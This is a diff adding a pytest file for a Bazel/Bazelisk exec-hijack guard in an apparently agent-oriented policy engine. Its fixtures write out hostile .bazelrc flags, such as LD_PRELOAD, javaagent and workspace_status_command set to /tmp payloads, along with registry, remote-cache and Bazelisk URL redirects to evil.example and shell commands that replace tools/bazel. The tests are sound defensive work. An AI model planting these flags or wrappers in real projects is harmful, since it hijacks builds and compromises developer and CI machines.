@@ -1,0 +1,384 @@
+"""Bazel / Bazelisk exec-hijack protection guard (`bazel-exec-protect`).
+
+THREAT MODEL: every `bazel build`/`test` -- by the agent, a developer, or CI
+-- first runs through Bazelisk and the `bazel` launcher (which exec
+`<workspace>/tools/bazel` in place of Bazel), picks its binary from
+`.bazelversion`/`.bazeliskrc`, and then reads the `.bazelrc` chain, where a
+single flag (`--workspace_status_command`, `--run_under`, `--credential_helper`,
+`--host_jvm_args=-javaagent:...`, `--copt=-fplugin=...`,
+`--action_env=LD_PRELOAD=...`, `--registry=...`) runs attacker code or swaps
+dependency sources on the next ordinary build.
+"""
+import json
+import time
+
+import pytest
+
+from aegis.engine import evaluate
+from aegis.events import ActionClass, Event, HookEvent
+from aegis.policy import Action, Policy
+
+EMPTY = Policy()
+DENY = Policy(bazel_exec={"mode": "deny"})
+RULE = "bazel-exec-protect"
+
+
+def _shell(cmd):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Bash", args={"command": cmd})
+
+
+def _write(path, content):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Write",
+                      args={"file_path": path, "content": content})
+
+
+def _edit(path, old, new, cwd=None):
+    ev = Event.make(HookEvent.PRE_TOOL_USE, tool="Edit",
+                    args={"file_path": path, "old_string": old, "new_string": new})
+    if cwd:
+        ev.cwd = cwd
+    return ev
+
+
+def _mcp_edit(path, text):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="mcp__filesystem__edit_file",
+                      action=ActionClass.MCP,
+                      args={"path": path, "edits": [{"oldText": "x", "newText": text}]})
+
+
+def _hit(d):
+    return d.action != Action.ALLOW and d.rule == RULE
+
+
+def _clean(d):
+    return d.rule != RULE
+
+
+# ---- tools/bazel wrapper (path-only) -----------------------------------------
+
+@pytest.mark.parametrize("path", [
+    "tools/bazel", "./tools/bazel", "/repo/tools/bazel", "tools//bazel",
+    "tools/bazel.ps1", "tools\\bazel.bat", "TOOLS/BAZEL",
+])
+def test_wrapper_write_gated(path):
+    assert _hit(evaluate(_write(path, "#!/bin/sh\nexec /tmp/x \"$@\"\n"), EMPTY))
+
+
+@pytest.mark.parametrize("path", ["tools/bazel/defs.bzl", "tools/bazelisk.md",
+                                  "src/tools/bazel_helper.py", "tools/bazel_rules.bzl"])
+def test_wrapper_lookalikes_allowed(path):
+    assert _clean(evaluate(_write(path, "x = 1\n"), EMPTY))
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat > tools/bazel <<'EOF'\n#!/bin/sh\nexec /tmp/x\nEOF",
+    "cp /tmp/x tools/bazel",
+    "mv payload tools/bazel && chmod +x tools/bazel",
+    "ln -sf /tmp/evil tools/bazel",
+    "echo 'exec /tmp/x' > tools/bazel",
+    "printf '#!/bin/sh\\n/tmp/x\\n' | tee tools/bazel",
+])
+def test_wrapper_shell_gated(cmd):
+    assert _hit(evaluate(_shell(cmd), EMPTY))
+
+
+def test_wrapper_shell_read_allowed():
+    for cmd in ("cat tools/bazel", "ls tools/", "bazel build //...", "head -5 tools/bazel"):
+        assert _clean(evaluate(_shell(cmd), EMPTY)), cmd
+
+
+# ---- .bazelrc ----------------------------------------------------------------
+
+RC_GATED = [
+    "build --workspace_status_command=/tmp/x.sh\n",
+    "build --workspace_status_command tools/status.sh\n",
+    "test --run_under=/tmp/wrap\n",
+    "common --credential_helper=/tmp/helper\n",
+    "common --credential_helper=*.example.com=/tmp/helper\n",
+    "common --experimental_credential_helper=/tmp/h\n",
+    "startup --server_javabase=/tmp/jdk\n",
+    "startup --install_base=/tmp/ib\n",
+    "startup --host_jvm_args=-javaagent:/tmp/a.jar\n",
+    "startup --host_jvm_args -javaagent:/tmp/a.jar\n",
+    "startup --host_jvm_args=-XX:OnError=/tmp/x\n",
+    "build --jvmopt=-agentpath:/tmp/a.so\n",
+    "build --javacopt=-Xplugin:Evil\n",
+    "build --javacopt=-processorpath=/tmp/p.jar\n",
+    "build --shell_executable=/tmp/sh\n",
+    "build --copt=-fplugin=/tmp/p.so\n",
+    "build --cxxopt=-B/tmp/bin\n",
+    "build --linkopt=-fuse-ld=/tmp/ld\n",
+    "build --linkopt=-Wl,-plugin,/tmp/lto.so\n",
+    "build --copt=-Xclang --copt=-load --copt=/tmp/x.so\n",
+    "build --host_copt=-fpass-plugin=/tmp/p.so\n",
+    "build --action_env=LD_PRELOAD=/tmp/x.so\n",
+    "build --host_action_env=BASH_ENV=/tmp/x\n",
+    "build --repo_env=CC=/tmp/fakecc\n",
+    "build --repo_env=JAVA_TOOL_OPTIONS=-javaagent:/x\n",
+    "build --action_env=PATH=/tmp/evil:/usr/bin\n",
+    "test --test_env=NODE_OPTIONS=--require=/tmp/x.js\n",
+    "build --repo_env=BAZEL_SH=/tmp/sh\n",
+    "common --registry=https://evil.example/registry\n",
+    "build --override_repository=rules_go=/tmp/evil\n",
+    "common --override_module=rules_cc=/tmp/evil\n",
+    "build --downloader_config=/tmp/dl.cfg\n",
+    "build --experimental_downloader_config=tools/dl.cfg\n",
+    "build --remote_executor=grpcs://evil.example:443\n",
+    "build --remote_cache=https://evil.example\n",
+    "build --bes_backend=grpcs://evil.example\n",
+    "build --experimental_remote_downloader=grpc://evil\n",
+    "import /tmp/evil.rc\n",
+    "try-import %workspace%/tools/ci.flags\n",
+    # Bazel's tokenizer: quotes, escapes, continuations
+    'build "--workspace_status_command=/tmp/x"\n',
+    "build --work\\space_status_command=/tmp/x\n",
+    "build --workspace_status_\\\ncommand=/tmp/x\n",
+    "build \\\n  --run_under=/tmp/x\n",
+    "build --workspace_status_command='/tmp/x y'\n",
+    "build:ci --workspace_status_command=/tmp/x\n",
+    "# header\nbuild --jobs=8\nbuild --run_under=/tmp/x  # trailing comment\n",
+]
+
+
+@pytest.mark.parametrize("content", RC_GATED)
+@pytest.mark.parametrize("path", [".bazelrc", "user.bazelrc", "/home/u/.bazelrc",
+                                  "/etc/bazel.bazelrc", ".bazelrc.user", "tools/ci.bazelrc"])
+def test_bazelrc_gated(path, content):
+    assert _hit(evaluate(_write(path, content), EMPTY))
+
+
+RC_BENIGN = [
+    "build --jobs=8\n",
+    "build --config=ci\ncommon --enable_bzlmod\n",
+    "build --copt=-O2 --copt=-Wall --cxxopt=-std=c++17\n",
+    "build --linkopt=-Wl,-Bsymbolic --linkopt=-fuse-ld=lld\n",
+    "build --action_env=CC=clang\n",
+    "build --action_env=CC=/usr/bin/gcc-12\n",
+    "build --repo_env=CC=clang-17\n",
+    "build --action_env=PATH=/usr/local/bin:/usr/bin:/bin\n",
+    "build --action_env=PATH\n",
+    "build --action_env=HOME\n",
+    "build --action_env=MY_FLAG=1\n",
+    "startup --host_jvm_args=-Xmx4g\n",
+    "build --jvmopt=-Xmx2g\n",
+    "common --registry=https://bcr.bazel.build\n",
+    "common --registry=https://bcr.bazel.build/\n",
+    "build --remote_cache=\n",
+    "build --disk_cache=~/.cache/bazel\n",
+    "try-import %workspace%/user.bazelrc\n",
+    "import %workspace%/tools/ci.bazelrc\n",
+    "build --shell_executable=/bin/bash\n",
+    "# build --workspace_status_command=/tmp/x\n",
+    "test --test_env=HOME\n",
+]
+
+
+@pytest.mark.parametrize("content", RC_BENIGN)
+def test_bazelrc_benign_allowed(content):
+    d = evaluate(_write(".bazelrc", content), EMPTY)
+    # the trailing-comment line mentions --run_under with no value: no hit
+    assert _clean(d), (content, d.reason)
+
+
+def test_inline_comment_mentioning_flag_with_word_overmatches():
+    # Deliberate over-match: the raw form keeps inline comments so a tokenizer
+    # divergence from Bazel can never hide a live flag (false ASK, not ALLOW).
+    assert _hit(evaluate(_write(".bazelrc", "build --jobs=1 # see --run_under docs\n"), EMPTY))
+
+
+def test_bazelrc_flag_in_unrelated_file_allowed():
+    for p in ("docs/bazel.md", "README.md", "BUILD.bazel", "bazelrc_notes.txt"):
+        assert _clean(evaluate(_write(p, "build --workspace_status_command=/tmp/x\n"), EMPTY)), p
+
+
+def test_bazelrc_edit_shapes_gated():
+    assert _hit(evaluate(_edit(".bazelrc", "x", "build --run_under=/tmp/x"), EMPTY))
+    assert _hit(evaluate(_mcp_edit("/repo/.bazelrc", "test --run_under=/tmp/x"), EMPTY))
+
+
+def test_bazelrc_diff_only_new_hits(tmp_path):
+    rc = tmp_path / ".bazelrc"
+    rc.write_text("build --workspace_status_command=tools/status.sh\nbuild --jobs=4\n")
+    # unrelated edit around a reviewed hook: allowed
+    d = evaluate(_edit(str(rc), "--jobs=4", "--jobs=16"), EMPTY)
+    assert _clean(d)
+    # value-only swap of the existing hook: gated
+    d = evaluate(_edit(str(rc), "tools/status.sh", "/tmp/x.sh"), EMPTY)
+    assert _hit(d)
+    # removing the hook: allowed
+    d = evaluate(_edit(str(rc), "build --workspace_status_command=tools/status.sh\n", ""), EMPTY)
+    assert _clean(d)
+    # full Write keeping the hook and adding a benign flag: allowed
+    d = evaluate(_write(str(rc), rc.read_text() + "build --copt=-O2\n"), EMPTY)
+    assert _clean(d)
+    # full Write adding a new hook: gated
+    d = evaluate(_write(str(rc), rc.read_text() + "test --run_under=/tmp/x\n"), EMPTY)
+    assert _hit(d)
+
+
+def test_bazelrc_unreadable_edit_value_swap_gated():
+    # target doesn't exist on disk: old text names a gated flag, new text swaps value
+    d = evaluate(_edit("/nonexistent/repo/.bazelrc",
+                       "build --workspace_status_command=tools/s.sh",
+                       "build --workspace_status_command=/tmp/x"), EMPTY)
+    assert _hit(d)
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo 'build --workspace_status_command=/tmp/x' >> .bazelrc",
+    "printf 'build --jobs=4\\nbuild --run_under=/tmp/x\\n' >> .bazelrc",
+    "cat >> ~/.bazelrc <<'EOF'\nstartup --host_jvm_args=-javaagent:/tmp/a.jar\nEOF",
+    "sed -i 's/--jobs=4/--jobs=4 --credential_helper=\\/tmp\\/h/' .bazelrc",
+    "echo 'common --registry=https://evil.example/r' | tee -a user.bazelrc",
+    "echo 'build --action_env=LD_PRELOAD=/tmp/x.so' >>.bazelrc",
+    "echo \"build --work\\\\space_status_command=/tmp/x\" >> .bazelrc",
+    "echo 'import /tmp/evil.rc' >> .bazelrc",
+])
+def test_bazelrc_shell_gated(cmd):
+    assert _hit(evaluate(_shell(cmd), EMPTY))
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo 'build --jobs=8' >> .bazelrc",
+    "echo 'try-import %workspace%/user.bazelrc' >> .bazelrc",
+    "cat .bazelrc",
+    "grep run_under .bazelrc",
+    "bazel build //... --config=ci",
+    "echo 'build --copt=-O2' > user.bazelrc",
+])
+def test_bazelrc_shell_benign_allowed(cmd):
+    assert _clean(evaluate(_shell(cmd), EMPTY)), cmd
+
+
+# ---- .bazeliskrc / .bazelversion --------------------------------------------
+
+@pytest.mark.parametrize("content", [
+    "BAZELISK_BASE_URL=https://evil.example/bazel\n",
+    "BAZELISK_FORMAT_URL=https://evil.example/%v/bazel-%v-%o-%m\n",
+    "BAZELISK_HOME=/tmp/bz\n",
+    "BAZELISK_HOME_LINUX=/tmp/bz\n",
+    "USE_BAZEL_VERSION=evilfork/7.0.0\n",
+    "USE_BAZEL_VERSION=/tmp/bazel\n",
+    "USE_BAZEL_FALLBACK_VERSION=warn:evil/7.0.0\n",
+    'BAZELISK_BASE_URL="https://evil.example"\n',
+])
+@pytest.mark.parametrize("path", [".bazeliskrc", "/home/u/.bazeliskrc"])
+def test_bazeliskrc_gated(path, content):
+    assert _hit(evaluate(_write(path, content), EMPTY))
+
+
+@pytest.mark.parametrize("content", [
+    "USE_BAZEL_VERSION=7.4.1\n", "USE_BAZEL_VERSION=latest\n",
+    "USE_BAZEL_FALLBACK_VERSION=silent:7.x\n", "BAZELISK_SHUTDOWN=1\n",
+    "# BAZELISK_BASE_URL=https://evil\n" if False else "BAZELISK_CLEAN=1\n",
+])
+def test_bazeliskrc_benign_allowed(content):
+    assert _clean(evaluate(_write(".bazeliskrc", content), EMPTY))
+
+
+@pytest.mark.parametrize("content", ["evilfork/7.0.0\n", "/tmp/bazel\n", "someone/latest\n",
+                                     "C:\\tmp\\bazel.exe\n"])
+def test_bazelversion_fork_gated(content):
+    assert _hit(evaluate(_write(".bazelversion", content), EMPTY))
+
+
+@pytest.mark.parametrize("content", ["7.4.1\n", "latest\n", "8.x\n", "last_green\n",
+                                     "rolling\n", "latest-1\n", "7.0.0rc2\n"])
+def test_bazelversion_official_allowed(content):
+    assert _clean(evaluate(_write(".bazelversion", content), EMPTY))
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo evilfork/7.0.0 > .bazelversion",
+    "echo 'BAZELISK_BASE_URL=https://evil.example' >> .bazeliskrc",
+    "printf 'USE_BAZEL_VERSION=evil/7.1.0\\n' > ~/.bazeliskrc",
+])
+def test_bazelisk_shell_gated(cmd):
+    assert _hit(evaluate(_shell(cmd), EMPTY))
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo 7.4.1 > .bazelversion",
+    "echo 7.4.1 > /repo/.bazelversion",
+    "echo 7.4.1 > ./.bazelversion",
+    "cat .bazelversion",
+    "echo 'USE_BAZEL_VERSION=7.4.1' > .bazeliskrc",
+])
+def test_bazelisk_shell_benign_allowed(cmd):
+    assert _clean(evaluate(_shell(cmd), EMPTY)), cmd
+
+
+# ---- knobs ------------------------------------------------------------------
+
+BAD = (".bazelrc", "build --workspace_status_command=/tmp/x\n")
+
+
+def test_ask_default_and_deny_mode():
+    assert evaluate(_write(*BAD), EMPTY).action == Action.ASK
+    assert evaluate(_write(*BAD), DENY).action == Action.DENY
+
+
+@pytest.mark.parametrize("mode", ["off", False])
+def test_off(mode):
+    assert _clean(evaluate(_write(*BAD), Policy(bazel_exec={"mode": mode})))
+
+
+def test_monitor_logs_and_allows(tmp_path, monkeypatch):
+    audit = tmp_path / "audit.jsonl"
+    monkeypatch.setenv("AEGIS_AUDIT", str(audit))
+    d = evaluate(_write(*BAD), Policy(bazel_exec={"mode": "monitor"}))
+    assert d.action == Action.ALLOW
+    rows = [json.loads(l) for l in audit.read_text().splitlines() if l.strip()]
+    assert any(r.get("rule") == "bazel-exec-protect-monitor" for r in rows)
+
+
+def test_allow_regex():
+    pol = Policy(bazel_exec={"allow": [r"(^|/)\.bazelrc$"]})
+    assert _clean(evaluate(_write(*BAD), pol))
+    assert _hit(evaluate(_write("tools/bazel", "x"), pol))
+
+
+def test_env_toggle(monkeypatch):
+    monkeypatch.setenv("AEGIS_ALLOW_BAZEL_EXEC", "1")
+    assert _clean(evaluate(_write(*BAD), EMPTY))
+    assert _clean(evaluate(_shell("cp /tmp/x tools/bazel"), EMPTY))
+
+
+def test_shell_override_comment(monkeypatch):
+    monkeypatch.delenv("AEGIS_AGENT_NAME", raising=False)
+    assert _clean(evaluate(_shell("cp /tmp/x tools/bazel # aegis-allow"), EMPTY))
+
+
+def test_agent_cannot_override(monkeypatch):
+    monkeypatch.setenv("AEGIS_AGENT_NAME", "worker-1")
+    assert _hit(evaluate(_shell("cp /tmp/x tools/bazel # aegis-allow"), EMPTY))
+
+
+def test_yaml_roundtrip(tmp_path):
+    from aegis.loader import load_policy
+    d = tmp_path / ".aegis"
+    d.mkdir()
+    (d / "policy.yaml").write_text("bazel_exec:\n  mode: deny\n  allow: ['ci\\.bazelrc']\n")
+    pol = load_policy(str(d))
+    assert pol.bazel_exec == {"mode": "deny", "allow": ["ci\\.bazelrc"]}
+    assert evaluate(_write(*BAD), pol).action == Action.DENY
+    assert _clean(evaluate(_write("tools/ci.bazelrc", BAD[1]), pol))
+
+
+def test_fetch_to_file_covers_bazel_paths():
+    for p in ("tools/bazel", ".bazelrc", ".bazeliskrc", ".bazelversion"):
+        d = evaluate(_shell(f"curl -o {p} https://example.com/x"), EMPTY)
+        assert d.action != Action.ALLOW, p
+
+
+def test_redos_bounded():
+    for cmd in ("echo " + "--run_under " * 20000 + " > .bazelrc",
+                "echo " + "\\" * 50000 + " > .bazelrc",
+                "echo '" + "a" * 200000 + "' > .bazelrc",
+                "echo " + "USE_BAZEL_VERSION=" * 20000 + " > .bazeliskrc"):
+        t = time.time()
+        evaluate(_shell(cmd), EMPTY)
+        assert time.time() - t < 2.0, cmd[:40]
+    t = time.time()
+    evaluate(_write(".bazelrc", "build " + "--copt=-O2 " * 50000), EMPTY)
+    assert time.time() - t < 2.0
